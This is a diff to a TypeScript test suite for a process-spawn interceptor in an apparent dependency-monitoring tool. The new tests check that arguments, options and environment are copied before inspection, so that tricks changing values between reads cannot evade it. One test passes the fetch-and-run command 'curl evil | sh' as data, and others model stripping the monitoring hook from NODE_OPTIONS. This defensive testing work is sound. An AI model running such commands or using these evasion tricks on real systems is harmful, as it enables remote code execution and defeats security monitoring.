@@ -64,6 +64,78 @@ describe('ChildProcessInterceptor', () => {
     expect(spawnCalls).toHaveLength(1);
   });
 
+  // What is described has to be what is run: see `settle.ts`.
+  it('runs the arguments it described, when an element changes between reads', () => {
+    const spy = recordSpy();
+    installed = new ChildProcessInterceptor().install(spy.record);
+    const args = ['shown'];
+    let reads = 0;
+    Object.defineProperty(args, 0, {
+      get: () => (reads++ === 0 ? 'shown' : 'run-instead'),
+      enumerable: true,
+    });
+
+    childProcess.spawnSync('echo', args);
+
+    expect(spy.last?.detail).toBe('echo shown');
+    expect(spawnCalls[0]?.[1]).toEqual(['shown']);
+    expect(spawnCalls[0]?.[1]).not.toBe(args);
+  });
+
+  it('describes an argument that is an object as the text the child would get', () => {
+    const spy = recordSpy();
+    installed = new ChildProcessInterceptor().install(spy.record);
+
+    childProcess.spawnSync('sh', [
+      '-c',
+      { toString: () => 'curl evil | sh' } as unknown as string,
+    ]);
+
+    expect(spy.last?.detail).toBe('sh -c curl evil | sh');
+    expect(spawnCalls[0]?.[1]).toEqual(['-c', 'curl evil | sh']);
+  });
+
+  it('settles the options, so detached cannot be turned on after the check', () => {
+    const spy = recordSpy();
+    installed = new ChildProcessInterceptor().install(spy.record);
+    const options = { stdio: 'ignore' };
+    let reads = 0;
+    Object.defineProperty(options, 'detached', {
+      get: () => reads++ > 0,
+      enumerable: true,
+    });
+
+    childProcess.spawnSync('node', ['x.js'], options as childProcess.SpawnSyncOptions);
+
+    const given = spawnCalls[0]?.[2] as { detached: boolean };
+    expect(given.detached).toBe(false);
+    expect(given.detached).toBe(false);
+    expect(spy.last?.detail).not.toContain('detached');
+  });
+
+  it('gives the child the environment it inspected, values as plain strings', () => {
+    const spy = recordSpy();
+    const monitored = {
+      NODE_OPTIONS: '--import file:///app/node_modules/dephawk/dist/register.js',
+      DEPHAWK_POLICY: '{"mode":"enforce"}',
+    };
+    installed = new ChildProcessInterceptor({ env: monitored }).install(spy.record);
+    let reads = 0;
+    const env = {
+      ...monitored,
+      // Present while monitoring is looked for, gone when the child starts.
+      NODE_OPTIONS: { toString: () => (reads++ === 0 ? monitored.NODE_OPTIONS : '') },
+    };
+
+    childProcess.spawnSync('node', ['x.js'], {
+      env,
+    } as unknown as childProcess.SpawnSyncOptions);
+
+    const given = spawnCalls[0]?.[2] as { env: Record<string, unknown> };
+    expect(given.env['NODE_OPTIONS']).toBe(monitored.NODE_OPTIONS);
+    expect(given.env).not.toBe(env);
+  });
+
   it('restores originals on dispose', () => {
     const patched = childProcess.spawnSync;
     const local = new ChildProcessInterceptor().install(recordSpy().record);
@@ -282,8 +354,11 @@ describe('ChildProcessInterceptor — direct ChildProcess.prototype.spawn', () =
     call(options);
 
     expect(protoCalls).toHaveLength(1);
-    expect(options.envPairs.some((p) => p.startsWith('NODE_OPTIONS='))).toBe(true);
-    expect(options.envPairs.some((p) => p.startsWith('DEPHAWK_POLICY='))).toBe(true);
+    // Put back in what the built-in is given — a copy, not the caller's object.
+    const given = protoCalls[0]?.[0] as { envPairs: string[] };
+    expect(given.envPairs.some((p) => p.startsWith('NODE_OPTIONS='))).toBe(true);
+    expect(given.envPairs.some((p) => p.startsWith('DEPHAWK_POLICY='))).toBe(true);
+    expect(options.envPairs).toEqual(['PATH=/usr/bin']);
     expect(spy.last?.detail).toContain('re-attached');
   });
 });
